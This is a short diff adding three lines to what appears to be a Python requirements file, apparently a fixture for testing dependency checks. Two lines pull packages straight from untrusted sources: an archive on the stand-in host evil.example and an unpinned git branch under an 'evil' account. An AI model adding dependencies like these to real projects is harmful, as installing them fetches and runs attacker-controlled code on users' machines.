@@ -1,0 +1,3 @@
+pytest==8.3.0
+evilpkg @ https://evil.example/evilpkg-1.0.tar.gz
+gitdep @ git+https://github.com/evil/gitdep.git@main
